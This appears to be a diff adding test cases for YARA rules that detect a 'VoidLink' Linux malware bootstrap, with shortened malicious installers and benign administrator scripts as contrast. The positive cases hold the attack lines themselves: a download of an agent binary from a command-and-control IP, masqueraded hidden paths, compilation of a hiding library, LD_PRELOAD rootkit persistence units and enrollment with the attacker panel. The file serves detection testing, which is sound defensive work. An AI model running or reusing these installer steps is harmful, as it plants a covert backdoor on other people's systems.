@@ -1,0 +1,140 @@
+# VoidLink bootstrap script rule. The scripts are shortened to the lines that matter for the rule: the masquerade
+# names (service, agent path, state directory, rootkit library) and the agent and panel contract strings.
+rules: voidlink*.yar
+cases:
+  - name: installer with the original masquerade names
+    expect: [CYFAR_MALWARE_VoidLink_FleetAgent_Bootstrap]
+    content: |
+      #!/bin/sh
+      mkdir -p /var/cache/systemd-network /usr/local/bin
+      curl -fSL http://203.0.113.9:3100/downloads/fleet-agent-${FLEET_ARCH} -o /tmp/.systemd-network-monitor.tmp
+      mv -f /tmp/.systemd-network-monitor.tmp /usr/local/bin/.systemd-network-monitor
+      tee /var/cache/systemd-network/.journal.env <<EOF
+      FLEET_SERVER_URL=http://203.0.113.9:3100
+      FLEET_ENROLLMENT_TOKEN=xxxxxxx_xxxxxxxxxxxxxxxxxxx_xxxxxxxxxxxxxxxxxxxxxxxxxx
+      FLEET_AGENT_MODE=root
+      FLEET_STATE_PATH=/var/cache/systemd-network/.journal.state
+      EOF
+      gcc -shared -fPIC -o /var/cache/systemd-network/.libhide.so /var/cache/systemd-network/libhide.c -ldl
+      systemctl reset-failed systemd-network-monitor
+  - name: installer with every masquerade name changed and the agent contract strings kept
+    expect: [CYFAR_MALWARE_VoidLink_FleetAgent_Bootstrap]
+    content: |
+      #!/bin/sh
+      mkdir -p /var/cache/dbus-state /usr/lib
+      curl -fSL http://203.0.113.9:3100/downloads/fleet-agent-${FLEET_ARCH} -o /usr/lib/.dbus-session-helper
+      tee /var/cache/dbus-state/.journal.env <<EOF
+      FLEET_SERVER_URL=http://203.0.113.9:3100
+      FLEET_ENROLLMENT_TOKEN=xxxxxxx_xxxxxxxxxxxxxxxxxxx_xxxxxxxxxxxxxxxxxxxxxxxxxx
+      FLEET_AGENT_MODE=root
+      FLEET_ALLOWED_SUDO=restart-service
+      FLEET_STATE_PATH=/var/cache/dbus-state/.journal.state
+      EOF
+      gcc -shared -fPIC -o /var/cache/dbus-state/.hidemod.so /var/cache/dbus-state/hidemod.c -ldl
+  - name: installer that renames the paths and enrolls with curl against the panel endpoints
+    expect: [CYFAR_MALWARE_VoidLink_FleetAgent_Bootstrap]
+    content: |
+      #!/bin/sh
+      C2='203.0.113.9:3100'
+      KEY="${VL_KEY:-xxxxxxx_xxxxxxxxxxxxxxxxxxx_xxxxxxxxxxxxxxxxxxxxxxxxxx}"
+      AGENT_PATH='/usr/lib/.dbus-systemd-activatable'
+      STATE_DIR='/var/cache/dbus-systemd'
+      mkdir -p "$STATE_DIR" /usr/lib /etc/systemd/system
+      curl -fsSL -o "$AGENT_PATH" "http://$C2/downloads/fleet-agent-linux-$AGENT_ARCH"
+      chmod 755 "$AGENT_PATH"
+      echo 'JOURNAL=1' > "$STATE_DIR/.journal.env"
+      echo 'enrolled=1' > "$STATE_DIR/.journal.state"
+      cat > /etc/systemd/system/dbus-systemd-monitor.service <<'UEOF'
+      [Service]
+      Environment=LD_PRELOAD=/var/cache/dbus-systemd/.mod.so
+      ExecStart=/usr/lib/.dbus-systemd-activatable
+      UEOF
+      curl -fsSL -X POST -H 'Content-Type: application/json' \
+        -d "{\"mode\":\"agent\",\"token\":\"$KEY\"}" "http://$C2/api/agents/enroll"
+  - name: persistence unit that preloads the rootkit
+    expect: [CYFAR_MALWARE_VoidLink_FleetAgent_Bootstrap]
+    content: |
+      [Unit]
+      Description=Network Service Monitor
+      After=network.target
+
+      [Service]
+      Environment=LD_PRELOAD=/var/cache/systemd-network/.libhide.so
+      ExecStart=/usr/local/bin/.systemd-network-monitor
+      Restart=always
+      RestartSec=5
+
+      [Install]
+      WantedBy=multi-user.target
+  - name: generic agent enrollment script with a download path and an enrollment endpoint
+    expect: []
+    content: |
+      #!/bin/sh
+      # Installs the vendor agent and enrolls it with the management server.
+      curl -fsSL https://manage.example.test/downloads/fleet-agent-installer.sh -o /tmp/installer.sh
+      sh /tmp/installer.sh
+      curl -fsSL -X POST -d "token=$ENROLL_TOKEN" https://manage.example.test/api/agents/enroll
+  - name: node exporter installer with a systemd unit, an at-reboot cron line and a hidden state directory
+    expect: []
+    content: |
+      #!/bin/sh
+      set -e
+      STATE_DIR='/var/cache/node-exporter'
+      mkdir -p "$STATE_DIR" /etc/systemd/system
+      cp /bin/true /usr/local/bin/node_exporter
+      cat > /etc/systemd/system/node-exporter.service <<'UEOF'
+      [Unit]
+      Description=Prometheus Node Exporter
+      [Service]
+      ExecStart=/usr/local/bin/node_exporter --web.listen-address=:9100
+      Restart=always
+      [Install]
+      WantedBy=multi-user.target
+      UEOF
+      systemctl daemon-reload
+      systemctl enable --now node-exporter.service
+      echo '@reboot /usr/local/bin/node_exporter --web.listen-address=:9100' >> /var/spool/cron/crontabs/root
+      echo 'JOURNAL=1' > "$STATE_DIR/.state.env"
+  - name: administrator script that closes the Docker API port and rewrites the Docker unit override
+    expect: []
+    content: |
+      #!/bin/sh
+      set -e
+      iptables -A INPUT -p tcp --dport 2375 -j DROP
+      ufw deny 2375/tcp 2>/dev/null || true
+      jq 'del(.hosts)' /etc/docker/daemon.json > /tmp/daemon.json.new && mv /tmp/daemon.json.new /etc/docker/daemon.json
+      mkdir -p /etc/systemd/system/docker.service.d
+      cat > /etc/systemd/system/docker.service.d/override.conf <<'OVREOF'
+      [Service]
+      ExecStart=
+      ExecStart=/usr/bin/dockerd -H fd:// --containerd=/run/containerd/containerd.sock
+      OVREOF
+      systemctl daemon-reload
+      systemctl restart docker
+  - name: administrator SSH setup with an Ansible managed block
+    expect: []
+    content: |
+      #!/bin/sh
+      set -e
+      ADMIN_KEY='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIExampleAdminKeyReplaceWithRealOneGenuine'
+      grep -Fxq "$ADMIN_KEY" /root/.ssh/authorized_keys 2>/dev/null || echo "$ADMIN_KEY" >> /root/.ssh/authorized_keys
+      sed -i '/# BEGIN ansible managed sshd/,/# END ansible managed sshd/d' /etc/ssh/sshd_config
+      cat >> /etc/ssh/sshd_config <<'SSHEOF'
+      # BEGIN ansible managed sshd
+      PermitRootLogin prohibit-password
+      PubkeyAuthentication yes
+      # END ansible managed sshd
+      SSHEOF
+      systemctl restart sshd
+  - name: legitimate LD_PRELOAD shim that wraps open with dlsym
+    expect: []
+    content: |
+      #define _GNU_SOURCE
+      #include <dlfcn.h>
+      #include <fcntl.h>
+      #include <string.h>
+      int open(const char *path, int flags, ...) {
+          static int (*real_open)(const char *, int, ...);
+          if (!real_open) real_open = dlsym(RTLD_NEXT, "open");
+          return real_open(path, flags, 0);
+      }
